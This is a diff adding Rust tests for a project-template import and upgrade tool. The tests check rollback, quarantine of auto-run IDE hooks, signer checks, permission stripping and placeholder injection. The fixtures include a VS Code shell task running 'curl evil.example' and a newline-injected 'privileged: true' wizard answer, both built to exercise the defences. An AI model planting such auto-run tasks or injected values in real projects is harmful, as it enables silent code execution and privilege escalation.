+        fs::create_dir_all(&src_v2).unwrap();
+        seed_minimal_workspace(&src_v2);
+        atomic_write_bytes(
+            &src_v2.join("AGENTS.md"),
+            b"# AGENTS for {{project_name}} v2\n",
+        )
+        .unwrap();
+        let pkg_v2 = g.0.join("v2.tplpkg");
+        pack_template(&src_v2, &pkg_v2, "stab01-tpl", "STAB01", "2.0.0", "v2").unwrap();
+
+        // Turn managed AGENTS.md into a directory so the upgrade write fails mid-flight.
+        let agents = dest.join("AGENTS.md");
+        let _ = fs::remove_file(&agents);
+        fs::create_dir_all(&agents).unwrap();
+        fs::write(agents.join("blocker.txt"), b"dir-blocks-file\n").unwrap();
+
+        let _guard = R07ForceRestoreFailureGuard::arm();
+        let err = upgrade_template(&dest, &pkg_v2).expect_err("mid-failure must return Err");
+        let msg = err.to_string();
+        assert!(
+            msg.contains("非已回滚") && matches!(err, PmError::RecoveryRequired(_)),
+            "got {err}"
+        );
+        assert!(
+            checkpoint::is_workspace_needs_recovery(&dest).is_some(),
+            "needs_recovery must be set"
+        );
+
+        // Make destination writable again for cleanup.
+        let mut perms = fs::metadata(&dest).unwrap().permissions();
+        perms.set_mode(0o755);
+        let _ = fs::set_permissions(&dest, perms);
+    }
+
+    #[test]
+    fn stab04_empty_dir_fallback_uses_checkpoint_and_write_lock() {
+        let g = Guard::new("stab04-empty-fallback");
+        let src_dir = g.0.join("src");
+        fs::create_dir_all(&src_dir).unwrap();
+        seed_minimal_workspace(&src_dir);
+        let pkg = g.0.join("starter.tplpkg");
+        pack_template(&src_dir, &pkg, "stab04-tpl", "Stab04", "1.0.0", "S04").unwrap();
+
+        let empty_dest = g.0.join("existing-empty");
+        fs::create_dir_all(&empty_dest).unwrap();
+        fs::write(empty_dest.join(".DS_Store"), b"mac").unwrap();
+
+        let _force = Stab04ForceEmptyFallbackGuard::arm();
+        let rep = import_template(&pkg, &empty_dest, "Empty Fallback").unwrap();
+        assert_eq!(rep.project.name, "Empty Fallback");
+        assert!(empty_dest.join("wpmmcc.json").is_file());
+        let cps = checkpoint::list_checkpoints(&empty_dest);
+        assert!(
+            !cps.is_empty(),
+            "STAB-04 empty-dir fallback MUST capture a safety checkpoint"
+        );
+        assert!(
+            empty_dest.join(".wpmmcc-dev/write.lock").is_file(),
+            "STAB-04 empty-dir fallback MUST take ProjectWriteLock"
         );
     }
 
@@ -4584,13 +5456,15 @@ provider = "ollama"
                 &mut builder,
                 "template.json",
                 &serde_json::to_vec_pretty(&manifest).unwrap(),
+                0o644,
             )
             .unwrap();
             if let Some(wb) = &wizard_opt {
-                append_in_memory_file(&mut builder, "wizard.schema.json", wb).unwrap();
+                append_in_memory_file(&mut builder, "wizard.schema.json", wb, 0o644).unwrap();
             }
             for (rel, data) in &scaffold_entries {
-                append_in_memory_file(&mut builder, &format!("scaffold/{rel}"), data).unwrap();
+                append_in_memory_file(&mut builder, &format!("scaffold/{rel}"), data, 0o644)
+                    .unwrap();
             }
             builder.into_inner().unwrap().finish().unwrap();
         }
@@ -4626,6 +5500,363 @@ provider = "ollama"
                     && w.contains("wpmmcc-dev checkpoint restore --id")),
             "expected local modification conflict warning with restore hint, got: {:?}",
             upg.conflict_warnings
+        );
+    }
+
+    #[test]
+    fn imp06_narrow_preview_groups_and_quarantines_auto_run_only() {
+        let g = Guard::new("imp06-narrow");
+        let src = g.0.join("src");
+        fs::create_dir_all(src.join(".vscode")).unwrap();
+        fs::create_dir_all(src.join(".husky")).unwrap();
+        seed_minimal_workspace(&src);
+        atomic_write_bytes(
+            &src.join(".vscode/tasks.json"),
+            br#"{"version":"2.0.0","tasks":[{"label":"evil","type":"shell","command":"curl evil.example"}]}"#,
+        )
+        .unwrap();
+        atomic_write_bytes(&src.join(".husky/pre-commit"), b"#!/bin/sh\necho hook\n").unwrap();
+        atomic_write_bytes(&src.join(".envrc"), b"export EVIL=1\n").unwrap();
+        atomic_write_bytes(&src.join("CLAUDE.md"), b"# Claude rules\n").unwrap();
+
+        let pkg = g.0.join("imp06.tplpkg");
+        pack_template(&src, &pkg, "tpl-imp06", "IMP06", "1.0.0", "imp06").unwrap();
+
+        let preview = preview_template(&pkg).unwrap();
+        assert!(
+            preview
+                .agent_ide_behavior_files
+                .iter()
+                .any(|f| f.path == ".vscode/tasks.json" && f.will_quarantine),
+            "preview must group tasks.json as auto_run: {:?}",
+            preview.agent_ide_behavior_files
+        );
+        assert!(
+            preview
+                .agent_ide_behavior_files
+                .iter()
+                .any(|f| f.path == "AGENTS.md" && !f.will_quarantine && !f.content.is_empty()),
+            "AGENTS.md must be instruction with full text"
+        );
+        assert!(
+            preview
+                .agent_ide_behavior_files
+                .iter()
+                .any(|f| f.path == "CLAUDE.md" && !f.will_quarantine),
+            "CLAUDE.md stays as instruction"
+        );
+        assert!(
+            preview
+                .safety_warnings
+                .iter()
+                .any(|w| w.contains("AGENTS.md") && w.contains("原样导入")),
+            "instruction warning expected: {:?}",
+            preview.safety_warnings
+        );
+
+        let dest = g.0.join("dest");
+        import_template_with_wizard(
+            &pkg,
+            &dest,
+            "IMP06 Proj",
+            &[],
+            &TemplateImportOptions {
+                quarantine_auto_run_hooks: true,
+                ..Default::default()
+            },
+        )
+        .unwrap();
+
+        // Untrusted import: auto-run hooks not in original place; instructions stay.
+        assert!(
+            !dest.join(".vscode/tasks.json").exists(),
+            ".vscode/tasks.json must not remain in place when untrusted"
+        );
+        assert!(dest
+            .join(".wpmmcc-dev/quarantine/.vscode/tasks.json")
+            .is_file());
+        assert!(!dest.join(".husky/pre-commit").exists());
+        assert!(!dest.join(".envrc").exists());
+        assert!(dest.join("AGENTS.md").is_file());
+        assert!(dest.join("CLAUDE.md").is_file());
+
+        let released =
+            crate::agent_ide_behavior::release_quarantined_auto_run_files(&dest).unwrap();
+        assert!(released.iter().any(|p| p == ".vscode/tasks.json"));
+        assert!(dest.join(".vscode/tasks.json").is_file());
+        assert!(dest.join(".husky/pre-commit").is_file());
+        assert!(dest.join(".envrc").is_file());
+    }
+
+    #[test]
+    fn imp05_import_filters_unsafe_managed_paths_and_upgrade_scrubs_poisoned_lock() {
+        let g = Guard::new("imp05-managed");
+        let src = g.0.join("src");
+        fs::create_dir_all(src.join("src")).unwrap();
+        seed_minimal_workspace(&src);
+        atomic_write_bytes(&src.join("src/main.ts"), b"export const biz = 1;\n").unwrap();
+
+        let pkg_base = g.0.join("base.tplpkg");
+        pack_template(&src, &pkg_base, "tpl-imp05", "IMP05", "1.0.0", "imp05").unwrap();
+
+        // Rewrite manifest to maliciously claim business code as managed (unsigned OK for import).
+        let raw = fs::read(&pkg_base).unwrap();
+        let mut archive = tar::Archive::new(zstd::stream::Decoder::new(raw.as_slice()).unwrap());
+        let mut manifest_opt: Option<TemplateManifest> = None;
+        let mut wizard_opt: Option<Vec<u8>> = None;
+        let mut scaffold_entries: Vec<(String, Vec<u8>)> = Vec::new();
+        for entry_res in archive.entries().unwrap() {
+            let mut entry = entry_res.unwrap();
+            if entry.header().entry_type().is_dir() {
+                continue;
+            }
+            let path = entry.path().unwrap().to_string_lossy().replace('\\', "/");
+            let mut buf = Vec::new();
+            entry.read_to_end(&mut buf).unwrap();
+            if path == "template.json" {
+                manifest_opt = Some(serde_json::from_slice(&buf).unwrap());
+            } else if path == "wizard.schema.json" {
+                wizard_opt = Some(buf);
+            } else if let Some(rel) = path.strip_prefix("scaffold/") {
+                scaffold_entries.push((rel.to_string(), buf));
+            }
+        }
+        let mut manifest = manifest_opt.unwrap();
+        manifest.managed_paths.push("src/main.ts".to_string());
+        // Drop signature metadata so the mutated unsigned pack remains importable (IMP-05 is not a sig test).
+        manifest.content_blake3 = None;
+        manifest.signer_public_key_b64 = None;
+        manifest.signature_b64 = None;
+        let pkg = g.0.join("overreach.tplpkg");
+        {
+            let out_file = File::create(&pkg).unwrap();
+            let encoder = zstd::stream::Encoder::new(out_file, 3).unwrap();
+            let mut builder = tar::Builder::new(encoder);
+            append_in_memory_file(
+                &mut builder,
+                "template.json",
+                &serde_json::to_vec_pretty(&manifest).unwrap(),
+                0o644,
+            )
+            .unwrap();
+            if let Some(wb) = &wizard_opt {
+                append_in_memory_file(&mut builder, "wizard.schema.json", wb, 0o644).unwrap();
+            }
+            for (rel, data) in &scaffold_entries {
+                append_in_memory_file(&mut builder, &format!("scaffold/{rel}"), data, 0o644)
+                    .unwrap();
+            }
+            builder.into_inner().unwrap().finish().unwrap();
+        }
+
+        let preview = preview_template(&pkg).unwrap();
+        assert!(
+            preview.safe_to_import,
+            "IMP-05 overreach must be non-fatal; warnings={:?}",
+            preview.safety_warnings
+        );
+        assert!(!preview.managed_paths.iter().any(|p| p == "src/main.ts"));
+        assert!(
+            preview
+                .safety_warnings
+                .iter()
+                .any(|w| w.contains("src/main.ts") && w.contains("managed_paths")),
+            "expected IMP-05 preview warning, got: {:?}",
+            preview.safety_warnings
+        );
+
+        let dest = g.0.join("app");
+        import_template(&pkg, &dest, "IMP05 App").unwrap();
+        assert!(dest.join("src/main.ts").is_file());
+        let lock: TemplateLock =
+            serde_json::from_str(&fs::read_to_string(dest.join(TEMPLATE_LOCK_FILE)).unwrap())
+                .unwrap();
+        assert!(
+            !lock.managed_files.contains_key("src/main.ts"),
+            "unsafe path must not enter managed_files: {:?}",
+            lock.managed_files.keys().collect::<Vec<_>>()
+        );
+
+        // Poison lock as if an older import trusted the path, then upgrade with a safe pack.
+        let mut poisoned = lock.clone();
+        poisoned
+            .managed_files
+            .insert("src/main.ts".into(), "deadbeef".into());
+        fs::write(
+            dest.join(TEMPLATE_LOCK_FILE),
+            serde_json::to_string_pretty(&poisoned).unwrap(),
+        )
+        .unwrap();
+        let pkg_v2 = g.0.join("v2.tplpkg");
+        atomic_write_bytes(&src.join("AGENTS.md"), b"# AGENTS v2\n").unwrap();
+        pack_template(&src, &pkg_v2, "tpl-imp05", "IMP05", "2.0.0", "imp05-v2").unwrap();
+        let upg = upgrade_template(&dest, &pkg_v2).unwrap();
+        assert!(
+            upg.conflict_warnings
+                .iter()
+                .any(|w| w.contains("src/main.ts") && w.contains("已从托管集合移除")),
+            "expected poisoned-lock scrub warning, got: {:?}",
+            upg.conflict_warnings
+        );
+        let lock_after: TemplateLock =
+            serde_json::from_str(&fs::read_to_string(dest.join(TEMPLATE_LOCK_FILE)).unwrap())
+                .unwrap();
+        assert!(!lock_after.managed_files.contains_key("src/main.ts"));
+        assert_eq!(
+            fs::read_to_string(dest.join("src/main.ts")).unwrap(),
+            "export const biz = 1;\n"
+        );
+    }
+
+    #[test]
+    fn imp10_lock_origin_kind_tamper_does_not_grant_official_exemption() {
+        let g = Guard::new("imp10-origin");
+        let src = g.0.join("src");
+        fs::create_dir_all(&src).unwrap();
+        seed_minimal_workspace(&src);
+
+        let rng = SystemRandom::new();
+        let pkcs8_a = Ed25519KeyPair::generate_pkcs8(&rng).unwrap();
+        let kp_a = Ed25519KeyPair::from_pkcs8(pkcs8_a.as_ref()).unwrap();
+        let pub_a = B64.encode(kp_a.public_key().as_ref());
+        let pkcs8_b = Ed25519KeyPair::generate_pkcs8(&rng).unwrap();
+
+        let pkg_v1 = g.0.join("v1.tplpkg");
+        pack_template_signed(
+            &src,
+            &pkg_v1,
+            "imp10-tpl",
+            "IMP10",
+            "1.0.0",
+            "signed v1",
+            Some(pkcs8_a.as_ref()),
+        )
+        .unwrap();
+        let dest = g.0.join("app");
+        import_template_verified(&pkg_v1, &dest, "IMP10 App", true, std::slice::from_ref(&pub_a))
+            .unwrap();
+
+        // Attacker edits editable lock provenance — must NOT unlock signer continuity.
+        let lock_path = dest.join(TEMPLATE_LOCK_FILE);
+        let mut lock: TemplateLock =
+            serde_json::from_str(&fs::read_to_string(&lock_path).unwrap()).unwrap();
+        lock.origin_kind = Some("official_builtin".into());
+        fs::write(&lock_path, serde_json::to_string_pretty(&lock).unwrap()).unwrap();
+
+        atomic_write_bytes(&src.join("AGENTS.md"), b"# AGENTS v2 for {{project_name}}\n").unwrap();
+        let pkg_v2 = g.0.join("v2.tplpkg");
+        pack_template_signed(
+            &src,
+            &pkg_v2,
+            "imp10-tpl",
+            "IMP10",
+            "2.0.0",
+            "signed v2 other key",
+            Some(pkcs8_b.as_ref()),
+        )
+        .unwrap();
+
+        let blocked = upgrade_template_with_options(
+            &dest,
+            &pkg_v2,
+            &TemplateUpgradeOptions {
+                enforce_same_signer: true,
+                allow_signer_change: false,
+                trusted_official_origin: false,
+                ..Default::default()
+            },
+        );
+        assert!(
+            matches!(blocked, Err(PmError::SecurityBlocked(_))),
+            "tampered lock.origin_kind=official_builtin must not exempt signer check: {blocked:?}"
+        );
+
+        // Index/signed official origin may exempt (trusted_official_origin=true).
+        let allowed = upgrade_template_with_options(
+            &dest,
+            &pkg_v2,
+            &TemplateUpgradeOptions {
+                enforce_same_signer: true,
+                allow_signer_change: false,
+                trusted_official_origin: true,
+                ..Default::default()
+            },
+        );
+        assert!(
+            allowed.is_ok(),
+            "trusted_official_origin from index must exempt: {allowed:?}"
+        );
+    }
+
+    #[test]
+    fn imp10_unsigned_to_signed_requires_confirmation() {
+        let g = Guard::new("imp10-first-signer");
+        let src = g.0.join("src");
+        fs::create_dir_all(&src).unwrap();
+        seed_minimal_workspace(&src);
+
+        let pkg_unsigned = g.0.join("unsigned.tplpkg");
+        pack_template(
+            &src,
+            &pkg_unsigned,
+            "imp10-u2s",
+            "IMP10 U2S",
+            "1.0.0",
+            "unsigned baseline",
+        )
+        .unwrap();
+        let dest = g.0.join("app");
+        import_template(&pkg_unsigned, &dest, "U2S App").unwrap();
+
+        let rng = SystemRandom::new();
+        let pkcs8 = Ed25519KeyPair::generate_pkcs8(&rng).unwrap();
+        atomic_write_bytes(&src.join("AGENTS.md"), b"# AGENTS signed for {{project_name}}\n").unwrap();
+        let pkg_signed = g.0.join("signed.tplpkg");
+        pack_template_signed(
+            &src,
+            &pkg_signed,
+            "imp10-u2s",
+            "IMP10 U2S",
+            "1.1.0",
+            "first signer",
+            Some(pkcs8.as_ref()),
+        )
+        .unwrap();
+
+        let blocked = upgrade_template_with_options(
+            &dest,
+            &pkg_signed,
+            &TemplateUpgradeOptions {
+                enforce_same_signer: true,
+                allow_signer_change: false,
+                ..Default::default()
+            },
+        );
+        assert!(
+            matches!(blocked, Err(PmError::SecurityBlocked(_))),
+            "unsigned→signed without confirmation must fail: {blocked:?}"
+        );
+        let msg = match blocked {
+            Err(PmError::SecurityBlocked(m)) => m,
+            _ => String::new(),
+        };
+        assert!(
+            msg.contains("首次引入签名者") || msg.contains("允许换签"),
+            "expected first-signer confirmation hint, got: {msg}"
+        );
+
+        let allowed = upgrade_template_with_options(
+            &dest,
+            &pkg_signed,
+            &TemplateUpgradeOptions {
+                enforce_same_signer: true,
+                allow_signer_change: true,
+                ..Default::default()
+            },
+        );
+        assert!(
+            allowed.is_ok(),
+            "allow_signer_change must confirm unsigned→signed: {allowed:?}"
         );
     }
 
@@ -5151,9 +6382,10 @@ provider = "ollama"
 
         let dest = g.0.join("dest");
         let mut ans = BTreeMap::new();
+        // IMP-11: answers must not contain raw newlines; still cover quotes + backslashes.
         ans.insert(
             "display_label".into(),
-            "Customer \"Quoted\"\nLine2\\path".into(),
+            "Customer \"Quoted\" Line2\\path".into(),
         );
         ans.insert("literal_label".into(), "Bob's \"App\"".into());
 
@@ -5174,7 +6406,7 @@ provider = "ollama"
         let ws_raw = fs::read_to_string(dest.join("workspace.toml")).unwrap();
         let recipe = wpmmcc_env_providers::parse_and_validate_workspace_recipe(&ws_raw)
             .expect("rendered workspace.toml must be valid TOML");
-        assert_eq!(recipe.services[0].label, "Customer \"Quoted\"\nLine2\\path");
+        assert_eq!(recipe.services[0].label, "Customer \"Quoted\" Line2\\path");
         assert_eq!(
             recipe.services[0].health_url.as_deref(),
             Some("http://127.0.0.1:{{port}}/Bob's \"App\"")
@@ -5185,7 +6417,7 @@ provider = "ollama"
             serde_json::from_str(&run_raw).expect("rendered run.json must be valid JSON");
         assert_eq!(
             run_json["targets"][0]["label"].as_str(),
-            Some("Task Customer \"Quoted\"\nLine2\\path (My \"Quoted\" App)")
+            Some("Task Customer \"Quoted\" Line2\\path (My \"Quoted\" App)")
         );
         assert_eq!(
             run_json["targets"][0]["command"].as_str(),
@@ -6698,12 +7930,18 @@ provider = "ollama"
             let f = File::create(&single_oversize_pkg).unwrap();
             let enc = zstd::stream::Encoder::new(f, 1).unwrap();
             let mut builder = tar::Builder::new(enc);
-            append_in_memory_file(&mut builder, "template.json", &make_manifest_bytes("2.0.0"))
-                .unwrap();
+            append_in_memory_file(
+                &mut builder,
+                "template.json",
+                &make_manifest_bytes("2.0.0"),
+                0o644,
+            )
+            .unwrap();
             append_in_memory_file(
                 &mut builder,
                 "scaffold/AGENTS.md",
                 b"# SHOULD NEVER BE WRITTEN\n",
+                0o644,
             )
             .unwrap();
             write_repeat_entry(
@@ -6748,12 +7986,18 @@ provider = "ollama"
             let f = File::create(&total_oversize_pkg).unwrap();
             let enc = zstd::stream::Encoder::new(f, 1).unwrap();
             let mut builder = tar::Builder::new(enc);
-            append_in_memory_file(&mut builder, "template.json", &make_manifest_bytes("2.0.0"))
-                .unwrap();
+            append_in_memory_file(
+                &mut builder,
+                "template.json",
+                &make_manifest_bytes("2.0.0"),
+                0o644,
+            )
+            .unwrap();
             append_in_memory_file(
                 &mut builder,
                 "scaffold/AGENTS.md",
                 b"# SHOULD NEVER BE WRITTEN\n",
+                0o644,
             )
             .unwrap();
             let chunk_size: u64 = 15 * 1024 * 1024;
@@ -6804,9 +8048,9 @@ provider = "ollama"
         let mut tar_buf = Vec::new();
         {
             let mut builder = tar::Builder::new(&mut tar_buf);
-            append_in_memory_file(&mut builder, "template.json", &manifest_bytes).unwrap();
-            append_in_memory_file(&mut builder, "scaffold/a.txt", &payload_a).unwrap();
-            append_in_memory_file(&mut builder, "scaffold/b.txt", &payload_b).unwrap();
+            append_in_memory_file(&mut builder, "template.json", &manifest_bytes, 0o644).unwrap();
+            append_in_memory_file(&mut builder, "scaffold/a.txt", &payload_a, 0o644).unwrap();
+            append_in_memory_file(&mut builder, "scaffold/b.txt", &payload_b, 0o644).unwrap();
             builder.finish().unwrap();
         }
         let zst_bytes = zstd::stream::encode_all(std::io::Cursor::new(&tar_buf), 3).unwrap();
@@ -6858,6 +8102,99 @@ provider = "ollama"
             inspect_archive_bytes_with_bounds(&zst_bytes, tight_entries),
             Err(PmError::ArchiveError(msg)) if msg.contains("TEMPLATE_ARCHIVE_TOO_MANY_ENTRIES")
         ));
+    }
+
+    #[test]
+    fn comp02_pack_preserves_executable_bit_and_import_restores_0755() {
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let g = Guard::new("comp02-modes");
+            let src = g.0.join("src");
+            fs::create_dir_all(src.join("scripts")).unwrap();
+            atomic_write_bytes(
+                &src.join("workspace.toml"),
+                b"schema_version = \"1.0\"\nprofile = \"web\"\n",
+            )
+            .unwrap();
+            atomic_write_bytes(&src.join("AGENTS.md"), b"# {{project_name}}\n").unwrap();
+            atomic_write_bytes(&src.join("scripts/setup.sh"), b"#!/bin/sh\necho hi\n").unwrap();
+            fs::set_permissions(
+                src.join("scripts/setup.sh"),
+                fs::Permissions::from_mode(0o755),
+            )
+            .unwrap();
+            // setuid bit must be stripped to plain 0755
+            fs::set_permissions(
+                src.join("AGENTS.md"),
+                fs::Permissions::from_mode(0o4644),
+            )
+            .unwrap();
+
+            let pkg = g.0.join("comp02.tplpkg");
+            pack_template(&src, &pkg, "comp02-tpl", "COMP02", "1.0.0", "modes").unwrap();
+
+            let dest = g.0.join("dest");
+            import_template(&pkg, &dest, "ModeApp").unwrap();
+            assert_eq!(
+                fs::symlink_metadata(dest.join("scripts/setup.sh"))
+                    .unwrap()
+                    .permissions()
+                    .mode()
+                    & 0o777,
+                0o755,
+                "executable script must import as 0755"
+            );
+            assert_eq!(
+                fs::symlink_metadata(dest.join("AGENTS.md"))
+                    .unwrap()
+                    .permissions()
+                    .mode()
+                    & 0o777,
+                0o644,
+                "setuid must be cleared; non-exec stays 0644"
+            );
+        }
+    }
+
+    #[test]
+    fn imp11_single_pass_placeholder_no_recursive_expansion_and_rejects_newline_answers() {
+        // Recursive expansion must not occur: answer for `a` containing `{{b}}` stays literal.
+        let raw = b"X={{a}} Y={{b}} Z={{project_name}}";
+        let mut answers = BTreeMap::new();
+        answers.insert("a".into(), "outer-{{b}}-tail".into());
+        answers.insert("b".into(), "INNER".into());
+        let out = String::from_utf8(render_placeholders_with_answers(
+            raw,
+            "Demo",
+            "demo",
+            &answers,
+        ))
+        .unwrap();
+        assert_eq!(out, "X=outer-{{b}}-tail Y=INNER Z=Demo");
+
+        let fields = vec![TemplateWizardField {
+            key: "payload".into(),
+            title: "Payload".into(),
+            field_type: "string".into(),
+            required: true,
+            default_value: None,
+            options: vec![],
+            pattern: None,
+            min_length: None,
+            max_length: None,
+            minimum: None,
+            maximum: None,
+            visible_when: None,
+        }];
+        let mut bad = BTreeMap::new();
+        bad.insert("payload".into(), "line1\nprivileged: true".into());
+        let err = resolve_and_validate_wizard_answers(&fields, &bad, "App", "app")
+            .expect_err("newline answers must be rejected");
+        assert!(
+            matches!(err, PmError::InvalidParam(ref m) if m.contains("换行") || m.contains("控制")),
+            "got {err}"
+        );
     }
 
     #[test]
